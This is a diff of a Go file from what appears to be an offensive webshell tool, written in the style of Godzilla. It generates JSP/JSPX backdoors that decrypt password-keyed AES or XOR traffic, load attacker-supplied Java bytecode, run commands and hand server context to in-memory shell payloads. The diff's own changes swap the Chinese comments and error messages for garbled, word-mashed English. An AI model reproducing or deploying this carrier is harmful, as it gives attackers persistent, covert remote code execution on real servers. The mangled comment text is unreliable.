@@ -1,24 +1,24 @@
 package webshell
 
-// carrier_java.go — Java 动态载荷的服务端载体（JSP/JSPX）与 wire 协议。
+// carrier_java.go — Java dynamicpayloadofserviceendcarrier（JSP/JSPX）and wire protocol。
 //
-// 与既有 jsp shell 的区别：
-//   既有模板把「JS 源码」塞给 Nashorn 引擎现编现跑，要求目标 JVM 带 JS 引擎
-//   （JDK 15+ 已移除 Nashorn，只能靠 jar 依赖续命），且每次都要传输整段源码。
-//   本载体只接收「字节码 + 操作名 + 参数」，用自定义 ClassLoader 直接 defineClass，
-//   反射调用 forang.Payload.run(op, args)。目标端不需要任何脚本引擎，也不需要
-//   编译环境；载荷能力由服务端编译期决定，改功能不用重新部署 shell。
+// andsincehave jsp shell ofareado not：
+//   sincehavetemplateto「JS source code」塞to Nashorn engineappeareditappearrun，requiretarget JVM carry JS engine
+//   （JDK 15+ alreadyremove Nashorn，onlycanrely jar dependencycontinuelife），andeachsecondaryallneedtransmitwholesegmentsource code。
+//   thiscarrieronlyreceive「bytecode + operationname + parameter」，usecustom ClassLoader direct defineClass，
+//   reflectioncall forang.Payload.run(op, args)。targetendnotneedneedanyscriptthisengine，alsonotneedneed
+//   compileenvironment；payloadcapabilitybyserviceendcompileperioddecideset，changefeatureno needheavynewdeploy shell。
 //
-// wire 格式（大端，全部在解密之后）：
-//   "FJ1"              3 字节魔数，防止把普通请求喂进来
-//   u16 + 类名          forang.Payload
-//   u16 + 操作名        exec / info / ping
-//   u16 arg 个数
-//     每个 arg：u32 长度 + UTF-8 字节（命令里可能带换行，所以不能拿分隔符拼）
-//   u32 + class 字节
+// wire format（bigend，allindecryptionofafter）：
+//   "FJ1"              3 byte魔count，防止togeneralpassrequest喂entercome
+//   u16 + classname          forang.Payload
+//   u16 + operationname        exec / info / ping
+//   u16 arg countcount
+//     each arg：u32 length + UTF-8 byte（commandherecancancarryswitchrow，socannotgetdivide隔符spell）
+//   u32 + class byte
 //
-// 载体侧把 Class 缓存在 application 作用域（键=class 字节的 MD5）：同一个 shell
-// 反复调用时不会每次新建 ClassLoader，避免长跑容器 Metaspace 缓慢泄漏。
+// carriersideto Class bufferexistin application dousedomain（key=class byteof MD5）：sameonecount shell
+// reverserepeatcallwhenwill noteachsecondarycreate ClassLoader，avoidlongrunallowdevice Metaspace buffer慢泄漏。
 
 import (
 	"encoding/binary"
@@ -27,19 +27,19 @@ import (
 	"strings"
 )
 
-// javaWireMagic 载荷魔数；改动必须同步 carrier 模板里的三个字节比较。
+// javaWireMagic payload魔count；changemovemustsync carrier templatehereofthreecountbytecompare。
 const javaWireMagic = "FJ1"
 
-// javaPayloadClassName 与服务端 Java 源码的包名类名一致。
+// javaPayloadClassName andserviceend Java source codeofpackagenameclassnameonecause。
 const javaPayloadClassName = "forang.Payload"
 
-// BuildJavaWire 组装载体请求体（明文，加密由 Encoder 负责）。
+// BuildJavaWire groupinstallcarrierrequestbody（brighttext，encryptionby Encoder 负责）。
 func BuildJavaWire(className, op string, args []string, class []byte) ([]byte, error) {
 	if className == "" || op == "" {
-		return nil, errors.New("java wire: 类名与操作名不能为空")
+		return nil, errors.New("java wire: classnameandoperationnamecannotisempty")
 	}
 	if len(class) == 0 {
-		return nil, errors.New("java wire: class 字节为空")
+		return nil, errors.New("java wire: class byteisempty")
 	}
 	out := make([]byte, 0, 3+2+len(className)+2+len(op)+2+len(class)+16)
 	out = append(out, javaWireMagic...)
@@ -48,7 +48,7 @@ func BuildJavaWire(className, op string, args []string, class []byte) ([]byte, e
 	out = appendU16(out, len(op))
 	out = append(out, op...)
 	if len(args) > 0xFFFF {
-		return nil, errors.New("java wire: 参数过多")
+		return nil, errors.New("java wire: parameterpassedmultiple")
 	}
 	out = appendU16(out, len(args))
 	for _, a := range args {
@@ -60,10 +60,10 @@ func BuildJavaWire(className, op string, args []string, class []byte) ([]byte, e
 	return out, nil
 }
 
-// ParseJavaWire 反向解析，供测试与审计使用（载体侧是 Java 实现的同款解析）。
+// ParseJavaWire reverseparse，supplytestandaudituseuse（carriersideis Java implementofsame款parse）。
 func ParseJavaWire(b []byte) (className, op string, args []string, class []byte, err error) {
 	if len(b) < 3 || string(b[:3]) != javaWireMagic {
-		return "", "", nil, nil, errors.New("java wire: 魔数不符")
+		return "", "", nil, nil, errors.New("java wire: 魔countnot符")
 	}
 	p := 3
 	className, err = readU16Str(b, &p)
@@ -96,7 +96,7 @@ func appendU32(b []byte, v int) []byte { return binary.BigEndian.AppendUint32(b,
 
 func readU16(b []byte, p *int) (int, error) {
 	if *p+2 > len(b) {
-		return 0, errors.New("java wire: 截断（u16）")
+		return 0, errors.New("java wire: truncate（u16）")
 	}
 	v := int(binary.BigEndian.Uint16(b[*p:]))
 	*p += 2
@@ -109,7 +109,7 @@ func readU16Str(b []byte, p *int) (string, error) {
 		return "", err
 	}
 	if *p+n > len(b) {
-		return "", errors.New("java wire: 截断（字符串）")
+		return "", errors.New("java wire: truncate（characterstring）")
 	}
 	s := string(b[*p : *p+n])
 	*p += n
@@ -126,22 +126,22 @@ func readU32Str(b []byte, p *int) (string, error) {
 
 func readU32Bytes(b []byte, p *int) ([]byte, error) {
 	if *p+4 > len(b) {
-		return nil, errors.New("java wire: 截断（u32）")
+		return nil, errors.New("java wire: truncate（u32）")
 	}
 	n := int(binary.BigEndian.Uint32(b[*p:]))
 	*p += 4
 	if n < 0 || *p+n > len(b) {
-		return nil, errors.New("java wire: 截断（载荷）")
+		return nil, errors.New("java wire: truncate（payload）")
 	}
 	out := b[*p : *p+n]
 	*p += n
 	return out, nil
 }
 
-// ---------- JSP 载体模板 ----------
+// ---------- JSP carriertemplate ----------
 
-// javaCarrierDecl 载体公共声明：wire 读取器 + MD5 + ClassLoader。
-// 放在 <%@ page %><%! ... %> 里，模板文本零输出（否则响应会多出空白字节）。
+// javaCarrierDecl carrierpublictotaldeclaration：wire readdevice + MD5 + ClassLoader。
+// putin <%@ page %><%! ... %> here，templatetextthiszerooutput（elsethenresponsesessionmultipleoutputemptywhitebyte）。
 const javaCarrierDecl = `<%@ page import="java.util.*,java.lang.reflect.*,java.security.*,javax.crypto.*,javax.crypto.spec.*" %><%!
     static int u16(byte[] d, int[] p) {
         int v = ((d[p[0]] & 0xff) << 8) | (d[p[0] + 1] & 0xff);
@@ -188,12 +188,12 @@ const javaCarrierDecl = `<%@ page import="java.util.*,java.lang.reflect.*,java.s
     }
 %>`
 
-// javaCarrierBody 主体：读 body → 解密（javaCarrierDecrypt 注入）→ 解析 wire → 加载执行。
+// javaCarrierBody mainbody：read body → decryption（javaCarrierDecrypt injection）→ parse wire → loadexecution。
 //
-// 读请求体刻意声明成 java.io.InputStream 而不是 javax.servlet.ServletInputStream：
-// Tomcat 10 起容器 API 换成 jakarta.servlet，写死 javax 类型会让载体在 Tomcat 10+
-// 直接编译失败。getInputStream() 的返回值在 javax / jakarta 两套 API 下都能赋给
-// InputStream，用父类型即可同时兼容。
+// readrequestbody刻meaningdeclarationbecome java.io.InputStream andnotis javax.servlet.ServletInputStream：
+// Tomcat 10 startallowdevice API switchbecome jakarta.servlet，write死 javax typesessionletcarrierin Tomcat 10+
+// directcompilefailed。getInputStream() ofreturnvaluein javax / jakarta twoset API belowallcan赋to
+// InputStream，usefathertypei.e.cansamewhencompatible。
 const javaCarrierBody = `<%try {
     java.io.InputStream in = request.getInputStream();
     java.io.ByteArrayOutputStream bo = new java.io.ByteArrayOutputStream();
@@ -223,8 +223,8 @@ const javaCarrierBody = `<%try {
         cache.put(key, c);
     }
     Method m = c.getMethod("run", new Class[]{String.class, String[].class});
-    // 把 JSP 上下文交给载荷：内存马要拿 ServletContext 才能找到 StandardContext。
-    // 用反射探测，老版本载荷没有 attach 方法时静默跳过（向后兼容）。
+    // to JSP abovebelowtextexchangetopayload：insideexisthorseneedget ServletContext justcanfindto StandardContext。
+    // usereflectionprobe，老versionpayloadno attach waywaywhensilentskippassed（towardsaftercompatible）。
     try {
         Method at = c.getMethod("attach", new Class[]{Object.class, Object.class});
         at.invoke(null, new Object[]{request, application});
@@ -236,10 +236,10 @@ const javaCarrierBody = `<%try {
     out.print("ERROR:" + t.getClass().getName() + (msg == null ? "" : ": " + msg));
 }%>`
 
-// 三种解密片段。key 派生必须与 encoders.go 完全一致：
+// threetypedecryptionfragment。key sendgeneratemustand encoders.go completefullonecause：
 //
-//	aes: md5(password) hex[:16] 的 ASCII 字节，作为 key 与 iv
-//	xor: md5(password+"godzilla") hex[:16] 的 ASCII 字节，循环异或
+//	aes: md5(password) hex[:16] of ASCII byte，dois key and iv
+//	xor: md5(password+"godzilla") hex[:16] of ASCII byte，循环异or
 const (
 	javaDecryptRaw = ``
 	javaDecryptAes = `    String k = md5("{{PASSWORD}}".getBytes("UTF-8")).substring(0, 16);
@@ -252,13 +252,13 @@ const (
     for (int i = 0; i < d.length; i++) { d[i] = (byte) (d[i] ^ kb[i % 16]); }`
 )
 
-// GenerateJavaCarrier 生成 Java 动态载荷的 JSP/JSPX 载体源码。
-// 只有 jsp/jspx 有意义：字节码加载依赖 java.*，asp/aspx/php 无此能力。
+// GenerateJavaCarrier generate Java dynamicpayloadof JSP/JSPX carriersource code。
+// onlyhave jsp/jspx havemeaningmeaning：bytecodeloaddependency java.*，asp/aspx/php nothiscapability。
 func GenerateJavaCarrier(scriptType, encoder, password string) (string, error) {
 	return GenerateJavaCarrierOpts(scriptType, encoder, password, GateOpts{})
 }
 
-// GenerateJavaCarrierOpts 生成 + Header Gate。
+// GenerateJavaCarrierOpts generate + Header Gate。
 func GenerateJavaCarrierOpts(scriptType, encoder, password string, gate GateOpts) (string, error) {
 	var dec string
 	switch encoder {
@@ -269,13 +269,13 @@ func GenerateJavaCarrierOpts(scriptType, encoder, password string, gate GateOpts
 	case "xor":
 		dec = javaDecryptXor
 	default:
-		return "", fmt.Errorf("java 载体不支持 %s 加密（支持 raw/aes/xor）", encoder)
+		return "", fmt.Errorf("java carriernotsupport %s encryption（support raw/aes/xor）", encoder)
 	}
 	if scriptType != "jsp" && scriptType != "jspx" {
-		return "", fmt.Errorf("java 载体只支持 jsp/jspx（收到 %s）", scriptType)
+		return "", fmt.Errorf("java carrieronlysupport jsp/jspx（receiveto %s）", scriptType)
 	}
 	if strings.TrimSpace(password) == "" {
-		return "", errors.New("java 载体需要连接密码")
+		return "", errors.New("java carrierneedneedconnectionpassword")
 	}
 	body := strings.ReplaceAll(javaCarrierBody, "{{DECRYPT}}", dec)
 	body = strings.ReplaceAll(body, "{{PASSWORD}}", escapeJavaString(password))
@@ -284,14 +284,14 @@ func GenerateJavaCarrierOpts(scriptType, encoder, password string, gate GateOpts
 		code = jspxWrap(code)
 	}
 	if gp := strings.TrimRight(gatePrefix(scriptType, gate), "\n"); gp != "" {
-		// gate 片段末尾的换行会在响应里多出一个空行，去掉
+		// gate fragment末tailofswitchrowsessioninresponseheremultipleoutputonecountemptyrow，remove
 		code = gp + code
 	}
 	return code, nil
 }
 
-// escapeJavaString 把密码塞进 Java 字符串字面量前做转义。
-// 既有模板直接字符串替换，密码里带引号/反斜杠就会编译失败——这里修掉。
+// escapeJavaString topassword塞enter Java characterstringcharacterfacevolumefrontdoconvertmeaning。
+// sincehavetemplatedirectcharacterstringreplaceswitch，passwordherecarryintroducenumber/reverse斜杠thensessioncompilefailed——thishere修drop。
 func escapeJavaString(s string) string {
 	var b strings.Builder
 	for _, r := range s {
